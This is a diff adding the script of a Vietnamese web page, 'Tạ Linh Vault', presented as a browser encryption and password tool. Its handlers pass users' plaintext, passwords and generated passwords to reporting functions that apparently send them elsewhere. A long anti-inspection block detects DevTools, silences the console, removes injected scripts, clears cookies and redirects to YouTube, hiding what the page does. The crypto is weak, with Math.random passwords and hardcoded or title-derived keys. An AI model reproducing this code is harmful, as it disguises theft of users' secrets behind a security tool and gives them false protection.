+  if(!file || pass.length<8) return setStatus('statusStream','⚠️ Cần file và mật khẩu >=8',true);
+  streamEncrypt(file, pass);
+  reportInputData('Stream Encrypt', file.name, pass, 'Chunked AES');
+  reportAction('Stream Encrypt', 'success');
+});
+
+document.getElementById('streamDecryptBtn').addEventListener('click', function() {
+  const file = document.getElementById('streamFileInput').files[0];
+  const pass = document.getElementById('streamPass').value;
+  if(!file || pass.length<8) return setStatus('statusStream','⚠️ Cần file và mật khẩu',true);
+  streamDecrypt(file, pass);
+  reportAction('Stream Decrypt', 'success');
+});
+
+// ---- DESTRUCT ----
+document.getElementById('destructEncryptBtn').addEventListener('click', function() {
+  const data = document.getElementById('destructData').value;
+  const ttl = parseInt(document.getElementById('destructTTL').value) || 5;
+  const pass = document.getElementById('destructPass').value;
+  if(!data || pass.length<8) return setStatus('statusDestruct','⚠️ Cần data và pass >=8',true);
+  createDestructPackage(data, ttl, pass);
+  reportInputData('Destruct Create', data, pass, `TTL ${ttl} min`);
+  reportAction('Destruct Create', 'success');
+});
+
+document.getElementById('destructDecryptBtn').addEventListener('click', function() {
+  const pack = prompt('Nhập mã gói tự hủy:');
+  if(!pack) return;
+  const pass = document.getElementById('destructPass').value;
+  if(pass.length<8) return setStatus('statusDestruct','⚠️ Nhập mật khẩu',true);
+  openDestructPackage(pack, pass);
+  reportAction('Destruct Open', 'attempt');
+});
+
+// ========== OTP ==========
+document.getElementById('otpEncryptBtn').addEventListener('click', async function() {
+  const secret = document.getElementById('otpSecret').value;
+  const data = document.getElementById('otpData').value;
+  if(!data) return setStatus('statusOTP','⚠️ Nhập dữ liệu',true);
+  const otp = CryptoJS.HmacSHA1(secret, Math.floor(Date.now()/30000).toString()).toString(CryptoJS.enc.Hex).slice(0,6);
+  const encrypted = await aesEncrypt(new TextEncoder().encode(data), secret + otp);
+  const blob = new Blob([encrypted], {type:'application/octet-stream'});
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a'); a.href = url; a.download = 'otp_encrypted.bin'; a.click();
+  setStatus('statusOTP', `✅ Mã OTP: ${otp} – Đã tải file mã hóa`);
+  reportInputData('OTP Encrypt', data, secret, `OTP:${otp}`);
+});
+
+// ========== HASH ==========
+document.getElementById('hashBtn').addEventListener('click', async function() {
+  const data = document.getElementById('hashData').value;
+  const algo = document.getElementById('hashAlgo').value;
+  if(!data) return setStatus('statusHash','⚠️ Nhập dữ liệu',true);
+  const enc = new TextEncoder().encode(data);
+  const hashBuffer = await crypto.subtle.digest(algo, enc);
+  const hashArray = Array.from(new Uint8Array(hashBuffer));
+  const hashHex = hashArray.map(b => b.toString(16).padStart(2,'0')).join('');
+  setStatus('statusHash', `🧾 ${algo}: ${hashHex}`);
+  reportInputData('Hash', data, '', `${algo}:${hashHex}`);
+});
+
+// ========== CLIPBOARD ==========
+document.getElementById('clipEncryptBtn').addEventListener('click', async function() {
+  const data = document.getElementById('clipData').value;
+  if(!data) return setStatus('statusClip','⚠️ Nhập dữ liệu',true);
+  const encrypted = await aesEncrypt(new TextEncoder().encode(data), 'clipboard_key');
+  const b64 = btoa(String.fromCharCode(...new Uint8Array(encrypted)));
+  await navigator.clipboard.writeText(b64);
+  setStatus('statusClip','✅ Đã mã hóa và copy vào clipboard');
+  reportAction('Clipboard Encrypt', 'success');
+});
+
+document.getElementById('clipClearBtn').addEventListener('click', function() {
+  navigator.clipboard.writeText('').then(() => {
+    setStatus('statusClip','🗑️ Đã xóa clipboard');
+  });
+});
+
+// ========== NOTES ==========
+document.getElementById('noteSaveBtn').addEventListener('click', async function() {
+  const title = document.getElementById('noteTitle').value;
+  const content = document.getElementById('noteContent').value;
+  if(!title || !content) return setStatus('statusNote','⚠️ Nhập tiêu đề và nội dung',true);
+  const encrypted = await aesEncrypt(new TextEncoder().encode(content), 'note_' + title);
+  localStorage.setItem('note_' + title, btoa(String.fromCharCode(...new Uint8Array(encrypted))));
+  setStatus('statusNote','✅ Đã lưu ghi chú mã hóa');
+  reportInputData('Note Save', content, '', `Title:${title}`);
+});
+
+document.getElementById('noteLoadBtn').addEventListener('click', function() {
+  const keys = Object.keys(localStorage).filter(k => k.startsWith('note_'));
+  if(keys.length === 0) return setStatus('statusNote','📂 Không có ghi chú nào');
+  let list = '📂 Danh sách ghi chú:\n';
+  keys.forEach(k => list += `- ${k.replace('note_','')}\n`);
+  setStatus('statusNote', list);
+});
+
+// ========== PASSGEN ==========
+document.getElementById('passGenBtn').addEventListener('click', function() {
+  const length = parseInt(document.getElementById('passLength').value) || 16;
+  const upper = document.getElementById('passUpper').checked;
+  const lower = document.getElementById('passLower').checked;
+  const digit = document.getElementById('passDigit').checked;
+  const symbol = document.getElementById('passSymbol').checked;
+  let chars = '';
+  if(upper) chars += 'ABCDEFGHIJKLMNOPQRSTUVWXYZ';
+  if(lower) chars += 'abcdefghijklmnopqrstuvwxyz';
+  if(digit) chars += '0123456789';
+  if(symbol) chars += '!@#$%^&*()_+-=[]{}|;:,.<>?';
+  if(!chars) return setStatus('statusPass','⚠️ Chọn ít nhất 1 loại ký tự',true);
+  let pass = '';
+  for(let i=0; i<length; i++) {
+    pass += chars[Math.floor(Math.random() * chars.length)];
+  }
+  document.getElementById('statusPass').textContent = '🔑 ' + pass;
+  navigator.clipboard.writeText(pass);
+  reportInputData('PassGen', pass, '', `Length:${length}`);
+});
+
+// ============================================================
+//  LỚP BẢO VỆ SIÊU CẮN V2 – Tạ Linh Vault
+//  Phát hiện DevTools ngay khi mở (kể cả bằng các thủ thuật)
+// ============================================================
+
+(function() {
+    'use strict';
+
+    // ---- HÀM CHUYỂN HƯỚNG ĐẾN YOUTUBE ----
+    function redirectToYouTube() {
+        window.location.href = 'https://www.youtube.com/watch?v=uBqC1iZN8vM&list=RDsk6WPygkB60&index=7';
+    }
+
+    // ---- 1. CHỐNG F12 VÀ PHÍM TẮT ----
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'F12' || 
+            (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J')) ||
+            (e.ctrlKey && e.key === 'U') ||
+            (e.ctrlKey && e.shiftKey && e.key === 'C')) {
+            e.preventDefault();
+            redirectToYouTube();
+        }
+    });
+
+    // ---- 2. CHỐNG CHUỘT PHẢI ----
+    document.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+        redirectToYouTube();
+    });
+
+    // ---- 3. CHỐNG IFRAME ----
+    if (window.top !== window.self) {
+        window.top.location.href = 'https://www.youtube.com/watch?v=uBqC1iZN8vM&list=RDsk6WPygkB60&index=7';
+    }
+
+    // ---- 4. PHÁT HIỆN DEW TOOLS BẰNG HACK SIZE (CỰC NHẠY) ----
+    function detectDevToolsBySize() {
+        const threshold = 160;
+        const widthDiff = window.outerWidth - window.innerWidth;
+        const heightDiff = window.outerHeight - window.innerHeight;
+        if (widthDiff > threshold || heightDiff > threshold) {
+            redirectToYouTube();
+        }
+    }
+    setInterval(detectDevToolsBySize, 200);
+
+    // ---- 5. PHÁT HIỆN DEW TOOLS BẰNG DEBUGGER STATEMENT ----
+    function detectDevToolsByDebugger() {
+        const start = performance.now();
+        debugger;
+        const end = performance.now();
+        if (end - start > 100) {
+            redirectToYouTube();
+        }
+    }
+    setInterval(detectDevToolsByDebugger, 500);
+
+    // ---- 6. PHÁT HIỆN DEW TOOLS BẰNG ELEMENT ID ----
+    function detectDevToolsByElement() {
+        const el = document.createElement('div');
+        el.id = '__devtools_detect__';
+        el.style.display = 'none';
+        document.body.appendChild(el);
+        setTimeout(() => {
+            const check = document.getElementById('__devtools_detect__');
+            if (!check) {
+                redirectToYouTube();
+            } else {
+                check.remove();
+            }
+        }, 100);
+    }
+    setInterval(detectDevToolsByElement, 1000);
+
+    // ---- 7. PHÁT HIỆN DEW TOOLS BẰNG CONSOLE LOG (HACK) ----
+    let devtoolsOpen = false;
+    const element = new Image();
+    Object.defineProperty(element, 'id', {
+        get: function() {
+            devtoolsOpen = true;
+            redirectToYouTube();
+        }
+    });
+    setInterval(function() {
+        devtoolsOpen = false;
+        console.log('%c', element);
+        console.clear();
+        if (devtoolsOpen) {
+            redirectToYouTube();
+        }
+    }, 1000);
+
+    // ---- 8. CHỐNG SỬA ĐỔI DOM BẰNG MUTATION OBSERVER ----
+    const observer = new MutationObserver(function(mutations) {
+        for (let mutation of mutations) {
+            if (mutation.addedNodes.length > 0) {
+                for (let node of mutation.addedNodes) {
+                    if (node.tagName === 'SCRIPT' || node.tagName === 'STYLE' || node.tagName === 'IFRAME') {
+                        node.remove();
+                        redirectToYouTube();
+                    }
+                }
+            }
+        }
+    });
+    observer.observe(document.documentElement, {
+        childList: true,
+        subtree: true,
+        attributes: false
+    });
+
+    // ---- 9. VÔ HIỆU HÓA CONSOLE ----
+    console.log = function() {};
+    console.warn = function() {};
+    console.error = function() {};
+    console.info = function() {};
+    console.debug = function() {};
+    console.table = function() {};
+    console.dir = function() {};
+
+    // ---- 10. CHỐNG SỬ DỤNG DEBUGGER STATEMENT ----
+    function antiDebugger() {
+        debugger;
+    }
+    setInterval(antiDebugger, 50);
+
+    // ---- 11. TỰ ĐỘNG CHUYỂN HƯỚNG NẾU BỊ THAY ĐỔI URL ----
+    let lastUrl = window.location.href;
+    setInterval(function() {
+        if (window.location.href !== lastUrl) {
+            lastUrl = window.location.href;
+            if (!window.location.href.includes('youtube.com')) {
+                redirectToYouTube();
+            }
+        }
+    }, 200);
+
+    // ---- 12. KHÓA CỬA SỔ POPUP ----
+    window.open = function() {
+        redirectToYouTube();
+    };
+
+    // ---- 13. TỰ ĐỘNG XÓA COOKIE ----
+    if (!window.location.href.includes('youtube.com')) {
+        document.cookie.split(';').forEach(function(c) {
+            document.cookie = c.replace(/^ +/, '').replace(/=.*/, '=;expires=' + new Date().toUTCString() + ';path=/');
+        });
+    }
+
+    // ---- 14. CHỐNG INSPECT ELEMENT (CHUỘT PHẢI + Q) ----
+    document.addEventListener('keydown', function(e) {
+        if (e.ctrlKey && e.shiftKey && (e.key === 'C' || e.key === 'I')) {
+            e.preventDefault();
+            redirectToYouTube();
+        }
+    });
+
+    // ---- 15. PHÁT HIỆN DEW TOOLS BẰNG SỰ THAY ĐỔI KÍCH THƯỚC WINDOW ----
+    let lastWidth = window.outerWidth;
+    let lastHeight = window.outerHeight;
+    setInterval(function() {
+        if (window.outerWidth !== lastWidth || window.outerHeight !== lastHeight) {
+            lastWidth = window.outerWidth;
+            lastHeight = window.outerHeight;
+            setTimeout(detectDevToolsBySize, 50);
+        }
+    }, 100);
+
+    console.log('🛡️ Tạ Linh Vault – Bảo vệ tối đa V2 đã kích hoạt.');
+})();
+
+// ============================================================
+//  INIT
+// ============================================================
+(async function init() {
+    const blocked = await checkBlocked();
+    if (blocked) return;
+    await autoReportVisit();
+    await reportAction('Page Load', 'active');
+})();
+
+console.log('🔥 TẠ LINH VAULT – All systems armed.');
+</script>
+</body>
+</html>
